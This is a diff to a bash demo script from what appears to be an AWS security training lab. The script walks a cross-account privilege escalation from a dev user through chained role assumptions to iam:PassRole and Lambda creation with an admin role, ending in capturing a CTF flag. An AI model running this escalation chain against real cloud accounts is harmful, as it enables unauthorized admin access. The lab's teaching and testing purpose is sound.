@@ -2,7 +2,7 @@
 
 # Cross-Account PassRole to Lambda Admin Attack Demo
 # This script demonstrates multi-hop cross-account privilege escalation via PassRole to Lambda admin
-# Path: pl-pathfinding-starting-user-dev -> pl-lambda-prod-updater -> pl-lambda-updater -> pl-Lambda-admin
+# Path: pl-dev-passrole-lambda-admin-starting-user -> pl-lambda-prod-updater -> pl-lambda-updater -> pl-Lambda-admin
 
 
 # Disable AWS CLI paging
@@ -36,7 +36,7 @@ show_attack_cmd() {
 }
 
 echo -e "${BLUE}=== Cross-Account PassRole to Lambda Admin Attack Demo ===${NC}"
-echo "Attack path: pl-pathfinding-starting-user-dev"
+echo "Attack path: pl-dev-passrole-lambda-admin-starting-user"
 echo "  -> pl-lambda-prod-updater (dev) -> pl-lambda-updater (prod)"
 echo "  -> iam:PassRole + lambda:CreateFunction -> admin access"
 echo ""
@@ -47,17 +47,20 @@ if ! command -v aws &> /dev/null; then
     exit 1
 fi
 
-# Check if we have the required profile
-if ! aws sts get-caller-identity --profile pl-pathfinding-starting-user-dev &> /dev/null; then
-    echo -e "${RED}Error: AWS profile 'pl-pathfinding-starting-user-dev' not found${NC}"
-    echo "Please configure the profile first."
-    exit 1
-fi
-
-# Retrieve readonly credentials for observation steps
+# Retrieve scenario credentials from Terraform outputs
 cd ../../../../../../..  # Navigate to root of terraform project
+MODULE_OUTPUT=$(terraform output -json 2>/dev/null | jq -r '.cross_account_dev_to_prod_multi_hop_passrole_lambda_admin.value // empty')
 READONLY_ACCESS_KEY=$(terraform output -raw prod_readonly_user_access_key_id 2>/dev/null)
 READONLY_SECRET_KEY=$(terraform output -raw prod_readonly_user_secret_access_key 2>/dev/null)
+STARTING_ACCESS_KEY_ID=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_access_key_id')
+STARTING_SECRET_ACCESS_KEY=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_secret_access_key')
+DEV_ROLE_ARN=$(echo "$MODULE_OUTPUT" | jq -r '.lambda_prod_updater_role_arn')
+
+if [ -z "$STARTING_ACCESS_KEY_ID" ] || [ "$STARTING_ACCESS_KEY_ID" == "null" ] || [ -z "$DEV_ROLE_ARN" ]; then
+    echo -e "${RED}Error: Could not find starting user credentials or dev role ARN in terraform output${NC}"
+    echo "Is the scenario deployed? (plabs apply with this scenario enabled)"
+    exit 1
+fi
 AWS_REGION=$(terraform output -raw aws_region 2>/dev/null || echo "us-east-1")
 
 if [ -z "$READONLY_ACCESS_KEY" ] || [ "$READONLY_ACCESS_KEY" == "null" ]; then
@@ -88,15 +91,13 @@ echo ""
 
 # [EXPLOIT] Step 1: Assume the dev lambda-prod-updater role
 echo -e "${YELLOW}Step 1: Assuming dev lambda-prod-updater role${NC}"
-show_cmd "Attacker" "aws sts get-caller-identity --profile pl-pathfinding-starting-user-dev --query 'Account' --output text"
-DEV_ACCOUNT_ID=$(aws sts get-caller-identity --profile pl-pathfinding-starting-user-dev --query 'Account' --output text)
-DEV_ROLE_ARN="arn:aws:iam::${DEV_ACCOUNT_ID}:role/pl-lambda-prod-updater"
-
 echo "Assuming role: $DEV_ROLE_ARN"
 
-show_attack_cmd "Attacker" "aws sts assume-role --profile pl-pathfinding-starting-user-dev --role-arn \"$DEV_ROLE_ARN\" --role-session-name \"lambda-prod-updater-session\" --output json"
+show_attack_cmd "Attacker" "aws sts assume-role --role-arn \"$DEV_ROLE_ARN\" --role-session-name \"lambda-prod-updater-session\" --output json"
+export AWS_ACCESS_KEY_ID="$STARTING_ACCESS_KEY_ID"
+export AWS_SECRET_ACCESS_KEY="$STARTING_SECRET_ACCESS_KEY"
+unset AWS_SESSION_TOKEN
 DEV_TEMP_CREDS=$(aws sts assume-role \
-    --profile pl-pathfinding-starting-user-dev \
     --role-arn "$DEV_ROLE_ARN" \
     --role-session-name "lambda-prod-updater-session" \
     --output json)
@@ -317,14 +318,14 @@ if [ "$ATTACK_SUCCESS" = "true" ]; then
     echo -e "${GREEN}✅ CTF FLAG CAPTURED!${NC}"
     echo -e "${GREEN}========================================${NC}"
     echo -e "\n${YELLOW}Attack Summary:${NC}"
-    echo "1. Dev user pl-pathfinding-starting-user-dev assumed dev role pl-lambda-prod-updater"
+    echo "1. Dev user pl-dev-passrole-lambda-admin-starting-user assumed dev role pl-lambda-prod-updater"
     echo "2. Dev role pl-lambda-prod-updater assumed prod role pl-lambda-updater cross-account"
     echo "3. Used iam:PassRole permission to create Lambda with admin role pl-Lambda-admin"
     echo "4. Lambda function executed with full admin privileges"
     echo "5. Lambda retrieved CTF flag from SSM Parameter Store: $FLAG_VALUE"
 
     echo -e "\n${YELLOW}Attack Path:${NC}"
-    echo -e "  pl-pathfinding-starting-user-dev → (sts:AssumeRole)"
+    echo -e "  pl-dev-passrole-lambda-admin-starting-user → (sts:AssumeRole)"
     echo -e "  → pl-lambda-prod-updater (dev) → (sts:AssumeRole cross-account)"
     echo -e "  → pl-lambda-updater (prod) → (iam:PassRole + lambda:CreateFunction)"
     echo -e "  → pl-Lambda-admin → (lambda:InvokeFunction)"
@@ -334,7 +335,7 @@ else
     echo "❌ ATTACK FAILED!"
     echo "=================="
     echo "The attack partially succeeded but failed to achieve admin privileges:"
-    echo "1. ✅ Dev user pl-pathfinding-starting-user-dev assumed dev role pl-lambda-prod-updater"
+    echo "1. ✅ Dev user pl-dev-passrole-lambda-admin-starting-user assumed dev role pl-lambda-prod-updater"
     echo "2. ✅ Dev role pl-lambda-prod-updater assumed prod role pl-lambda-updater"
     echo "3. ✅ Used iam:PassRole permission to create Lambda with admin role"
     echo "4. ❌ Lambda function execution failed or did not demonstrate admin privileges"
